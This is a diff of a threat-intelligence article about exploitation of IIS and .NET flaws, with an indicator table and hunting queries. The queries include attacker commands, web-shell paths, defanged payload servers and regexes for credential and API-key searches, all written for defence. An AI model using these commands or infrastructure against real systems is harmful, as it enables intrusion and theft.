+    <p><b>Cynet</b> <span class="kind" data-kind="verified">read in full</span> saw scripts printing <code>ARTEX-FLEET-</code> status lines (<code>DL</code>, <code>PROC</code>, <code>NET</code>, <code>REUSE</code>, <code>ERR</code>) while installing the <code>v8agent.exe</code> Field Effect reported (SHA-256 <code>958313a5d79f9746dfc993f86b27f14a5b1afde8828c4ce6b1a250317eb2a93e</code>), saved as <code>%TEMP%\svchost.exe</code> or <code>svchost2.exe</code>, then checking whether security software had killed it. Cynet says ARTEX was released on GitHub in mid-2026 and "later removed after threat actors began abusing it", and mentions an FBI FLASH alert in November; Microsoft also refers to "the FBI PSA and flash update". We haven't read the FBI documents. Cynet also lists a web shell, <code>C:\inetpub\wwwroot\nxw3b.aspx</code> (commands in a parameter named <code>c</code>); <code>certutil.exe</code> copied into the web root as <code>c.exe</code>; whole web roots packed with <code>tar -cf %TEMP%\s.tar -C "C:\inetpub\wwwroot"</code>; GodPotato as <code>grs.exe</code> (SHA-256 <code>27b17a1ebe7ce651ece0cb3a4992c8e696e0d83703613adb97f9b1446bd65768</code>) writing <code>C:\Windows\Temp\nem_&lt;8 hex&gt;.txt</code>; and output files in the NetworkService profile's Temp folder: "Checking only C:\Windows\TEMP\ leaves a major forensic blind spot."</p>
     <h3 id="firsthand">Seen first-hand: going after API keys</h3>
     <aside class="callout" data-kind="verified">
       <p class="callout-label">First-hand: seen by the author on affected servers</p>
@@ -329,14 +362,15 @@ iis
       <li><span class="kind" data-kind="verified">read</span> <b>Kaseya</b> saw it first at 09:22 UTC on 9 December and, "Within the first day we saw it on more than 200 servers protected by Datto EDR". It lists two more web shell names, <code>health.aspx</code> and <code>svc_</code> plus six characters, staging files in <code>C:\Users\Public</code>, and a download address assembled at run time to dodge searches (all in the <a href="#iocs">indicator table</a>).</li>
       <li><span class="kind" data-kind="verified">read</span> <b>VulnCheck</b>'s canaries "began detecting exploitation" shortly after 9 a.m. Eastern on 9 December. <b>watchTowr</b>'s honeypots captured in-the-wild exploitation the same day.</li>
       <li><span class="kind" data-kind="reported">reported</span> <b>GreyNoise</b> recorded nearly 220 events, the earliest at 23:24 UTC on 8 December, mostly from IP addresses in France, BleepingComputer reports; Searchlight cites the same time. <b>Previdian</b> counted "a little more than 1,900 attempts from 50 unique attacker IP addresses", and <b>Blackpoint</b> saw a Windows variant of the TDGate remote access trojan delivered, both via BleepingComputer.</li>
+      <li><span class="kind" data-kind="verified">read</span> <b>SANS</b> moved its Internet Storm Center threat level back to green on 11 December: NemesIIS, iis2bleed "and related issues have reached 'steady state'". One request it captured used the exploit to check whether earlier malware was still installed: <code>winhost.exe</code> of exactly 5,063,680 bytes or <code>agent.exe</code> of 11,773,952 bytes, in <code>WinHost</code> folders under <code>C:\ProgramData</code>, <code>C:\Windows\Temp</code>, <code>C:\Users\Public</code> and the .NET Framework folder. Another diary shows a payload fetched from <code>64.204.80[.]111</code> (<code>VMware.exe</code>, saved as <code>%TEMP%\v.exe</code>).</li>
       <li><span class="kind" data-kind="verified">read</span> Many attempts fail. Kevin Beaumont: "most of the spray and pray people doing NemesIIS don’t yet understand that x86 folder paths don’t work on AMD64 so their payloads don’t work". He adds that it's "easy to do" right. Don't count on attackers staying confused.</li>
     </ul>
-    <p>Nobody has attributed the activity to a named group. Huntress: "We do not attribute the activity to a named actor." Field Effect says the activity may involve more than one actor. Bitdefender separates one large automated campaign from "two smaller, separate patterns" that "use different servers".</p>
+    <p>Nobody has attributed the activity to a named group. Huntress: "We do not attribute the activity to a named actor." Field Effect says the activity may involve more than one actor. Bitdefender separates one large automated campaign from "two smaller, separate patterns" that "use different servers". Microsoft names a tool, ARTEX, not an actor, and Infrawatch describes one "Chinese-speaking actor" among many.</p>
   </section>
 
   <section id="iocs" class="article-sec" aria-labelledby="iocs-h">
     <h2 id="iocs-h">Indicators of compromise</h2>
-    <p>From Huntress's reports (all four updates and its indicator file), Field Effect's (through Update 6), Bitdefender's and Rapid7's reports, CERT-EU's advisory, and what we've seen first-hand. Random values change on every host, so match the fixed parts. We leave out the addresses attacks come <em>from</em>, because they change constantly (Rapid7 lists 16 <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/#indicators-of-compromise">in its post</a>), and list only the servers that payloads come from or report to. Bitdefender's <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">full list</a> has every port and path it saw, and Huntress's <a href="https://github.com/huntresslabs/threat-intel/blob/main/2026/2026-12/20261210_IoC_NemesIIS.csv">CSV</a> has all its hashes.</p>
+    <p>From Huntress's reports (through update 8, and its indicator file), Field Effect's (through Update 9), Bitdefender's, Rapid7's, Arctic Wolf's, Kaseya's, Cynet's and Microsoft's reports, SANS's diaries, CERT-EU's advisory, and what we've seen first-hand. Random values change on every host, so match the fixed parts. We leave out the addresses attacks come <em>from</em>, because they change constantly (Rapid7 lists 16 <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/#indicators-of-compromise">in its post</a>), and list only the servers that payloads come from or report to. Bitdefender's <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">full list</a> has every port and path it saw, and Huntress's <a href="https://github.com/huntresslabs/threat-intel/blob/main/2026/2026-12/20261210_IoC_NemesIIS.csv">CSV</a> has all its hashes.</p>
     <div class="table-wrap">
       <table class="pred-table ioc-table">
         <thead><tr><th scope="col">Where</th><th scope="col">Indicator</th><th scope="col">What it is</th><th scope="col">Source</th></tr></thead>
@@ -451,6 +485,25 @@ iis
           <tr><td>Network</td><td><code>hxxp://182.255.88[.]100/install-1.bat</code>, saved as <code>C:\Windows\Temp\i.bat</code> (SHA-256 <code>8c73ad1d52bc67b0fcb4b9a1b1b29ea242ba3fc8efbe3e89230d9e106da33863</code>)</td><td>Installer fetched with <code>certutil</code></td><td>Guardz (one intrusion; link to CVE-2026-105519 inferred)</td></tr>
           <tr><td>Command</td><td><code>NemesIISEND-9c1f</code>, <code>NEMESIIS-DL</code></td><td>Markers around commands</td><td>Guardz</td></tr>
           <tr><td>File</td><td><code>C:\ProgramData\MinerMonitor\staging\</code>, <code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.sys</code></td><td>Miner staging; in Guardz's telemetry but not found on the host</td><td>Guardz</td></tr>
+          <tr><td>Process</td><td><code>MSBuild.exe /nologo /v:q /nr:false /m:1 "C:\ProgramData\DeviceHealth_&lt;ID&gt;\project.xml"</code> from a task under <code>\Microsoft\Windows\DeviceHealth\</code>; <code>C:\ProgramData\DeviceHealth_marker_&lt;id&gt;.txt</code></td><td>Ransomware launcher, run as SYSTEM; the task deletes itself</td><td>Huntress</td></tr>
+          <tr><td>File</td><td><code>FileEncryptor20.dll</code> (mutex <code>Global\WinSingle</code>); files ending <code>.sorry</code>, <code>.tmpab</code>, <code>.tmpac</code>; note <code>README.md</code></td><td>Ransomware, loaded in memory</td><td>Huntress, Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>198.211.104[.]54</code>: <code>GET /favicon.ico</code>, <code>Host: google[.]com</code>, user agent starting <code>Chrome-</code></td><td>Ransomware check-in</td><td>Huntress</td></tr>
+          <tr><td>Network</td><td><code>hxxp://149.104.111[.]81</code> (<code>/nw2.exe</code>, <code>/hit</code>, <code>/x/</code>, <code>/xt/</code>); <code>130.94.37[.]220</code></td><td>TdAgent loaders and payload</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>nwt.exe</code> in <code>%TEMP%</code>, <code>C:\Windows\Temp</code>, <code>C:\ProgramData</code> or <code>%PUBLIC%</code> (SHA-256 <code>241e5259ce7f12e1b92d8cd6c60496ddd027bbb089955830415a561a1bb1119f</code>); tasks <code>WinNetCacheSvc</code>, <code>WinNetCacheSvcBoot</code>; Run value <code>WinNetCacheSvc</code>; mutex <code>Global\TdAgentSingleInstance</code></td><td>TdAgent (TDGate) backdoor</td><td>Arctic Wolf</td></tr>
+          <tr><td>Network</td><td>Paths under <code>/Q1fc8a9OCb7AsC6f/</code> (<code>wsGate</code>, <code>wsTunnel</code>, <code>httpsGate</code>, <code>poolGate</code>), over Cloudflare Workers; <code>gulf[.]moneroocean[.]stream</code></td><td>TdAgent command traffic and mining</td><td>Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>hxxp://167.172.148[.]209/7d7f94ffc8.ps1</code></td><td>Ransomware wave</td><td>Arctic Wolf</td></tr>
+          <tr><td>Command</td><td><code>artex-</code> plus digits (<code>cmd /c echo artex-7421</code>); <code>ARTEX-FLEET-</code> status lines</td><td>ARTEX markers</td><td>Microsoft, Cynet</td></tr>
+          <tr><td>File</td><td><code>sh.aspx</code> written by <code>srv.exe</code> under an Office Web Apps web root</td><td>ARTEX web shell attempt</td><td>Microsoft</td></tr>
+          <tr><td>File</td><td><code>C:\inetpub\wwwroot\default_jsbg.ashx</code> (SHA-256 <code>02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0</code>); <code>X-Correlation-ID</code> request header; <code>X-Cache</code> on a fake IIS 404</td><td>Encrypted web shell that always answers 404</td><td>Field Effect</td></tr>
+          <tr><td>Command</td><td><code>hxxp://3024601841:1999/c</code>, which is <code>180.71.194[.]241</code></td><td>Payload address written as a decimal number</td><td>Field Effect</td></tr>
+          <tr><td>Command</td><td><code>~~D~~</code>, <code>~~DNS~~</code>, <code>~~W~~</code>, <code>~~DA~~</code>, <code>~~U~~</code>, <code>~~C~~</code>, <code>~~END~~</code></td><td>Domain discovery output labels</td><td>Field Effect</td></tr>
+          <tr><td>Process</td><td><code>WmiPrvSE.exe</code> starting <code>notepad++.exe</code>, or <code>notepad++.exe</code> in <code>C:\ProgramData</code> or <code>C:\Windows\Temp</code>; tasks <code>npp_&lt;number&gt;</code>; <code>.q7x</code> registered in <code>web.config</code>; <code>RECOVERY INFORMATION.txt</code> and <code>.rox</code> files</td><td>Side-loaded backdoor, web shells and Mallox</td><td>Field Effect, citing other researchers</td></tr>
+          <tr><td>File</td><td><code>C:\inetpub\wwwroot\nxw3b.aspx</code>, <code>C:\inetpub\wwwroot\c.exe</code>, <code>%TEMP%\s.tar</code>, <code>C:\Windows\Temp\nem_&lt;8 hex&gt;.txt</code>; <code>grs.exe</code> (SHA-256 <code>27b17a1ebe7ce651ece0cb3a4992c8e696e0d83703613adb97f9b1446bd65768</code>); <code>v8agent.exe</code> (SHA-256 <code>958313a5d79f9746dfc993f86b27f14a5b1afde8828c4ce6b1a250317eb2a93e</code>)</td><td>Web shell, copied certutil, web root archive, GodPotato and its output, the FleetAgent implant</td><td>Cynet</td></tr>
+          <tr><td>Network</td><td><code>ftp://194.36.178[.]241/upsupx3.txt</code>; <code>193.239.166[.]54:81</code> (<code>/ip</code>, <code>/report</code>, <code>/report.php</code>, <code>/upsupx3.txt</code>); <code>nms_stage.exe</code> (SHA-256 <code>65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a</code>)</td><td>Command servers for <code>nms_stage.exe</code></td><td>Huntress</td></tr>
+          <tr><td>Network</td><td><code>hxxp://45.86.68[.]64/1.ps1</code> (SHA-256 <code>802d0178d4577b71094561bf590cb682c0fb4fcb8d5797e6ad4c2ade4f23edb9</code>)</td><td>Script run in memory, so the hash only helps tools that hash downloads</td><td>Huntress, Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>64.204.80[.]111</code> (<code>VMware.exe</code>, saved as <code>%TEMP%\v.exe</code>)</td><td>Payload server</td><td>SANS</td></tr>
+          <tr><td>File</td><td><code>WinHost\winhost.exe</code> of 5,063,680 bytes or <code>WinHost\agent.exe</code> of 11,773,952 bytes, under <code>C:\ProgramData</code>, <code>C:\Windows\Temp</code>, <code>C:\Users\Public</code> or the .NET Framework folder; markers <code>WIN_THERE</code>, <code>AGENT_THERE</code></td><td>An implant an attacker checked was still installed</td><td>SANS</td></tr>
+          <tr><td>IIS log</td><td>A cookieless token such as <code>(X(A))</code>, then <code>/..?\..\</code> and <code>WebResource.axd</code></td><td>CVE-2026-105519 request shape</td><td>Microsoft</td></tr>
         </tbody>
       </table>
     </div>
@@ -473,7 +526,7 @@ iis
     or (InitiatingProcessParentFileName =~ "w3wp.exe" and InitiatingProcessFileName in~ ("cmd.exe", "powershell.exe"))
 | where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
     "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "systeminfo.exe",
-    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "type.exe", "systeminfo.exe", "arp.exe", "mshta.exe")
+    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "type.exe", "systeminfo.exe", "arp.exe", "mshta.exe", "tar.exe")
 | extend Match = case(
     ProcessCommandLine has_any ("ENDNMSS", "NEMESIIS-END", "NEMESIIS-CMD", "__NEMESIIS_DONE__")
         or ProcessCommandLine matches regex @"@@[0-9a-fA-F]{10}:\d+:[BE]@@", "Field Effect, Sophos: NemesIIS tooling markers",
@@ -507,6 +560,10 @@ iis
     ProcessCommandLine contains "connectionString", "Huntress: secret search",
     ProcessCommandLine matches regex @"AKIA|sk-ant-|sk-proj-|AIza|hf_|ghp_|xoxb-|\.aws\\credentials", "Seen first-hand: API token search",
     ProcessCommandLine contains "GodPotato", "Huntress: privilege escalation tool",
+    ProcessCommandLine matches regex @"(?i)\bartex-\d+|ARTEX-FLEET-", "Microsoft, Cynet: ARTEX markers",
+    ProcessCommandLine matches regex @"~~(D|DNS|W|DA|U|C|END)~~", "Field Effect: domain discovery labels",
+    ProcessCommandLine matches regex @"(?i)https?://(\d{8,10}|0x[0-9a-f]{8})(:\d+)?/", "Field Effect: address written as a number",
+    ProcessCommandLine matches regex @"(?i)default_jsbg|nxw3b|\.q7x\b|\\s\.tar|nw2\.exe|nwt\.exe|7d7f94ffc8|149\.104\.111\.81|167\.172\.148\.209|64\.204\.80\.111|PrintSpoofer|\\Temp\\nem_[0-9a-f]{8}\.txt|WIN_THERE|AGENT_THERE", "Field Effect, Arctic Wolf, Cynet, SANS, Microsoft: web shells, archives and payloads",
     "w3wp.exe child: review")
 | project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
     InitiatingProcessFileName, InitiatingProcessCommandLine, Match
@@ -529,6 +586,10 @@ iis
     or FolderPath in~ (@"C:\ProgramData\WinHost\winhost.exe", @"C:\Users\Public\updater.exe", @"C:\Users\Public\client.exe")
     or FileName =~ "cve.exe"
     or ProcessCommandLine matches regex @"(?i)\bnet1?(\.exe)?\s+user\s+svc_iis"
+    or (FileName =~ "MSBuild.exe" and ProcessCommandLine contains @"\ProgramData\DeviceHealth_")
+    or (FileName =~ "notepad++.exe" and (InitiatingProcessFileName =~ "WmiPrvSE.exe" or FolderPath startswith @"C:\ProgramData\" or FolderPath startswith @"C:\Windows\Temp\"))
+    or FileName in~ ("nwt.exe", "grs.exe", "nms_stage.exe")
+    or ProcessCommandLine matches regex @"(?i)WinNetCacheSvc|/tn\s+""?npp_\d+|\bartex-\d+|ARTEX-FLEET-|~~DA~~|https?://\d{8,10}(:\d+)?/"
 | extend ViaIIS = InitiatingProcessFileName =~ "w3wp.exe" or InitiatingProcessParentFileName =~ "w3wp.exe"
 | project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
     InitiatingProcessFileName, InitiatingProcessParentFileName, ViaIIS
@@ -549,14 +610,17 @@ iis
     <p>Files and network indicators: payload and command servers from every report, web shell and persistence file names, Field Effect's and Huntress's hashes, the processes the Cobalt Strike beacon hides in, and requests to the cloud metadata service (<code>169.254.169.254</code>). Sites that use managed identities make those requests by design, so check which pools normally do:</p>
     <pre class="code"><code>let iocIps = dynamic(["149.104.111.71", "212.83.162.37", "38.33.129.162", "38.33.135.99", "129.226.91.205", "38.102.85.181", "45.39.198.18",
     "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158",
-    "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137", "182.255.88.100"]);
+    "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137", "182.255.88.100",
+    "149.104.111.81", "130.94.37.220", "167.172.148.209", "198.211.104.54", "194.36.178.241", "193.239.166.54", "64.204.80.111"]);
 let iocHosts = dynamic(["kaquanhao.oss-cn-hongkong.aliyuncs.com", "45-39-198-18.sslip.io",
-    "179.43.175.22.nip.io", "888317.xyz", "f1push-eino.workers.dev", "pub-9156483da38d45109355f96a7ae12cc1.r2.dev", "infraestrutura-dab.workers.dev", "relay.coral-86.eu.org"]);
+    "179.43.175.22.nip.io", "888317.xyz", "f1push-eino.workers.dev", "pub-9156483da38d45109355f96a7ae12cc1.r2.dev", "infraestrutura-dab.workers.dev", "relay.coral-86.eu.org",
+    "moneroocean.stream"]);
 // Files on disk only: the stager script (Wmdrb) runs in memory, so its hash never shows up in file events
 let iocHashes = dynamic(["0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7", "56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666",
     "f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41", "848b00a1917641c94c516f7df6f76cd15430067227fdcb8dbefb75645c8f2259", "64e12790ce9c2034a88f5ab07bbce5ff7f44a0709e06b908a52df239b0ab8cdb", "a976f0d51770b827dc18a34203d5553d09c95834183e8a614b648ce5f8963e01",
     "0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3", "1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0", "1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96", "29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa", "30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2", "3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb", "5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257", "7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe", "904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9", "90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64", "92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd", "99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820", "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28", "9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b", "a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636", "a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0", "bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d",
-    "3203fba3bb9aae8e212b10dd67e6b03f1643ca4b27e6d4d16218a8f741ae0f3a", "8c73ad1d52bc67b0fcb4b9a1b1b29ea242ba3fc8efbe3e89230d9e106da33863"]);
+    "3203fba3bb9aae8e212b10dd67e6b03f1643ca4b27e6d4d16218a8f741ae0f3a", "8c73ad1d52bc67b0fcb4b9a1b1b29ea242ba3fc8efbe3e89230d9e106da33863",
+    "241e5259ce7f12e1b92d8cd6c60496ddd027bbb089955830415a561a1bb1119f", "02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0", "27b17a1ebe7ce651ece0cb3a4992c8e696e0d83703613adb97f9b1446bd65768", "65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a", "958313a5d79f9746dfc993f86b27f14a5b1afde8828c4ce6b1a250317eb2a93e"]);
 union
     (DeviceFileEvents
     | where Timestamp &gt; datetime(2026-11-25)
@@ -588,13 +652,20 @@ union
         or FolderPath =~ @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.sys"
         or FolderPath matches regex @"(?i)\\inetpub\\wwwroot\\(health|svc_[a-z0-9]{6})\.aspx$"
         or (InitiatingProcessFileName in~ ("w3wp.exe", "certutil.exe") and FileName matches regex @"(?i)\.(aspx|ashx|asmx|config)$")
+        or FolderPath startswith @"C:\ProgramData\DeviceHealth_"
+        or FileName matches regex @"(?i)\.(sorry|tmpab|tmpac|rox|q7x)$"
+        or FileName in~ ("FileEncryptor20.dll", "nwt.exe", "default_jsbg.ashx", "nxw3b.aspx", "grs.exe", "nms_stage.exe", "s.tar", "RECOVERY INFORMATION.txt")
+        or FolderPath =~ @"C:\inetpub\wwwroot\c.exe"
+        or (FolderPath startswith @"C:\Windows\Temp\" and FileName matches regex @"(?i)^nem_[0-9a-f]{8}\.txt$")
+        or (FileName =~ "sh.aspx" and InitiatingProcessFileName =~ "srv.exe")
+        or (FolderPath has @"\WinHost\" and FileName in~ ("winhost.exe", "agent.exe"))
     | project Timestamp, DeviceName, Kind = "file", ActionType, Detail = FolderPath,
         InitiatingProcessFileName, InitiatingProcessCommandLine),
     (DeviceNetworkEvents
     | where Timestamp &gt; datetime(2026-11-25)
     | where RemoteIP in (iocIps) or RemoteUrl has_any (iocHosts) or ipv4_is_in_range(RemoteIP, "38.33.137.0/24")
         or RemotePort == 21053
-        or (RemotePort in (4999, 5999) and InitiatingProcessFileName in~ ("powershell.exe", "pwsh.exe", "sqlps.exe"))
+        or (RemotePort in (1999, 4999, 5999, 9999) and InitiatingProcessFileName in~ ("powershell.exe", "pwsh.exe", "sqlps.exe"))
         or (RemoteUrl has_any ("webhook.site", "ntfy.sh") and InitiatingProcessFileName in~ ("w3wp.exe", "cmd.exe", "powershell.exe", "pwsh.exe", "curl.exe"))
         or (RemoteIPType == "Public" and (InitiatingProcessFileName =~ "werfault.exe" or InitiatingProcessCommandLine has "-k wksvc")
             and not(RemoteUrl has_any ("microsoft.com", "windows.com")))
@@ -609,10 +680,10 @@ union
 | extend PipeName = tostring(parse_json(AdditionalFields).PipeName)
 | where PipeName matches regex @"(?i)[0-9a-f]{32}[\\/]pipe[\\/]spoolss$"
 | project Timestamp, DeviceName, PipeName, InitiatingProcessFileName, InitiatingProcessCommandLine, InitiatingProcessAccountName</code></pre>
-    <p>Registry persistence and the miner's Defender exclusion (Field Effect, Huntress):</p>
+    <p>Registry persistence and the miner's Defender exclusion (Field Effect, Huntress, Arctic Wolf):</p>
     <pre class="code"><code>DeviceRegistryEvents
 | where Timestamp &gt; datetime(2026-12-08)
-| where (RegistryValueName =~ "WinComponent" and RegistryKey has @"\CurrentVersion\Run")
+| where (RegistryValueName in~ ("WinComponent", "WinNetCacheSvc") and RegistryKey has @"\CurrentVersion\Run")
     or (RegistryKey has @"\Windows Defender\Exclusions\Paths" and RegistryValueName has @"ProgramData\netsvc")
 | project Timestamp, DeviceName, ActionType, RegistryKey, RegistryValueName, RegistryValueData,
     InitiatingProcessFileName, InitiatingProcessCommandLine</code></pre>
@@ -644,6 +715,23 @@ AlertInfo
 | join kind=leftouter (AlertEvidence | where EntityType == "Machine" | distinct AlertId, DeviceName) on AlertId
 | project Timestamp, Title, Severity, DeviceName, AlertId
 | order by Timestamp asc</code></pre>
+    <p>Defender Antivirus detections for the exploit families Microsoft names. This is Microsoft's own query from its 11 December guidance, with <code>IISLeak</code> added because Microsoft lists <code>Exploit:Script/IISLeak.A</code> for CVE-2026-105519 but its query leaves it out:</p>
+    <pre class="code"><code>DeviceEvents
+| where Timestamp &gt;= ago(14d)
+| where ActionType == "AntivirusDetection"
+| extend ThreatName = tostring(parse_json(AdditionalFields).ThreatName)
+| where ThreatName has_any ("IISNemes", "IISMemLeak", "IISLeak", "IISAuthBypass")
+| project Timestamp, DeviceName, ActionType, ThreatName, FileName, FolderPath, InitiatingProcessFileName, InitiatingProcessCommandLine
+| order by Timestamp desc</code></pre>
+    <p>Scheduled tasks from the reports: the ransomware's one-shot task in a <code>DeviceHealth</code> folder (it deletes itself, so look for creation), TdAgent's, the Notepad++ backdoor's, and the earlier persistence names. Check that a <code>DeviceHealth</code> task's action runs <code>MSBuild.exe</code> with a project file in <code>C:\ProgramData</code>:</p>
+    <pre class="code"><code>DeviceEvents
+| where Timestamp &gt; datetime(2026-12-08)
+| where ActionType in ("ScheduledTaskCreated", "ScheduledTaskUpdated")
+| extend TaskName = tostring(parse_json(AdditionalFields).TaskName)
+| where TaskName has @"\DeviceHealth\"
+    or TaskName matches regex @"(?i)\\(WinNetCacheSvc(Boot)?|npp_\d+|WinComponent|WinUpdate|WinWatchdog|MicrosoftEdgeUpdateTask[0-9a-f]{4})$"
+| project Timestamp, DeviceName, ActionType, TaskName, AdditionalFields, InitiatingProcessFileName, InitiatingProcessCommandLine
+| order by Timestamp asc</code></pre>
 
     <h3 id="hunt-sentinel">Microsoft Sentinel (IIS logs, KQL)</h3>
     <p>For IIS logs collected into the <code>W3CIISLog</code> table. The process queries above also work in Sentinel if Defender XDR data is connected.</p>
@@ -662,6 +750,8 @@ AlertInfo
     csUserAgent contains "nemesiis", "NemesIIS tool user agent (Rapid7)",
     Uri matches regex @"(?i)X-Marker|(?:#|%23)If(?:[+\s]|%20)P=0", "in-process probe or exploit structure (Field Effect)",
     Uri matches regex @"(?i)/lib_\w+\.aspx", "web shell (Field Effect): review",
+    Uri matches regex @"(?i)/(default_jsbg\.ashx|nxw3b\.aspx|c\.exe)\b|\.q7x\b", "web shell or copied tool (Field Effect, Cynet): review",
+    Uri matches regex @"(?i)/\.\.\?(\\|%5C)\.\.(\\|%5C).*WebResource\.axd", "CVE-2026-105519 request shape (Microsoft)",
     strlen(csUriStem) &gt;= 250 and csUriStem matches regex @"/\.{3,}/", "long path with ... segments: review",
     csUriStem matches regex @"/\([A-Z]\([^)/]*\)\)/", "cookieless session token: review",
     "")
@@ -696,7 +786,9 @@ W3CIISLog
     or RenderedDescription contains "&lt;# Validate cluster"
     or RenderedDescription has_any ("ARTEX-P5-", "avkiller", "WinWatchdog", "45.86.68.64", "nemesiis2026", "EdgeComponentStaging", "GodPotato",
         "ValidationKeyInternal", "DecryptionKeyInternal")
+    or RenderedDescription matches regex @"(?i)artex-|PrintSpoofer|default_jsbg|WinNetCacheSvc|nw2\.exe|3024601841"
 | extend Match = case(
+    RenderedDescription matches regex @"(?i)artex-|PrintSpoofer|default_jsbg|WinNetCacheSvc|nw2\.exe|3024601841", "ARTEX, TdAgent or a new web shell (Microsoft, Cynet, Arctic Wolf, Field Effect)",
     RenderedDescription has_any ("ARTEX-P5-", "avkiller", "WinWatchdog"), "security-tool killer and persistence (Field Effect)",
     RenderedDescription has_any ("45.86.68.64", "nemesiis2026"), "script download (Field Effect)",
     RenderedDescription has "EdgeComponentStaging", "Python implant (Huntress)",
@@ -723,9 +815,10 @@ W3CIISLog
     or ipv4_is_in_range(DestinationIP, "38.33.137.0/24")
     or DestinationIP in ("38.33.129.162", "38.33.135.99", "212.83.162.37", "149.104.111.71", "129.226.91.205", "38.102.85.181", "45.39.198.18",
         "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158",
-        "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137", "182.255.88.100")
+        "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137", "182.255.88.100",
+        "149.104.111.81", "130.94.37.220", "167.172.148.209", "198.211.104.54", "194.36.178.241", "193.239.166.54", "64.204.80.111")
     or RequestURL has_any ("45-39-198-18.sslip.io", "179.43.175.22.nip.io", "888317.xyz", "f1push-eino.workers.dev", "pub-9156483da38d45109355f96a7ae12cc1.r2.dev", "filebin.net/nemesiis2026",
-        "infraestrutura-dab.workers.dev", "relay.coral-86.eu.org")
+        "infraestrutura-dab.workers.dev", "relay.coral-86.eu.org", "/Q1fc8a9OCb7AsC6f/", "moneroocean.stream", "3024601841", "7d7f94ffc8.ps1")
 | project TimeGenerated, DeviceVendor, DeviceProduct, SourceIP, DestinationIP, DestinationPort,
     RequestURL, RequestClientApplication
 | order by TimeGenerated asc</code></pre>
@@ -742,7 +835,7 @@ W3CIISLog
 | eval child=mvindex(split(image, "\\"), -1)
 | where in(child, "cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
     "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "vbc.exe",
-    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe", "mshta.exe")
+    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "systeminfo.exe", "arp.exe", "mshta.exe", "tar.exe")
 | eval finding=case(child=="vbc.exe", "compile (Huntress saw two per exploit request)",
     match(cmd, "ENDNMSS|NEMESIIS-END|NEMESIIS-CMD|__NEMESIIS_DONE__|@@[0-9a-fA-F]{10}:[0-9]+:[BE]@@"), "NemesIIS tooling markers (Field Effect, Sophos)",
     match(cmd, "(?i)ARTEX-P5-|WinWatchdog|WinComponent|avkiller"), "security-tool killer and persistence (Field Effect)",
@@ -771,6 +864,10 @@ W3CIISLog
     match(cmd, "(?i)-EncodedCommand|iex[(]irm[(]"), "PowerShell payload",
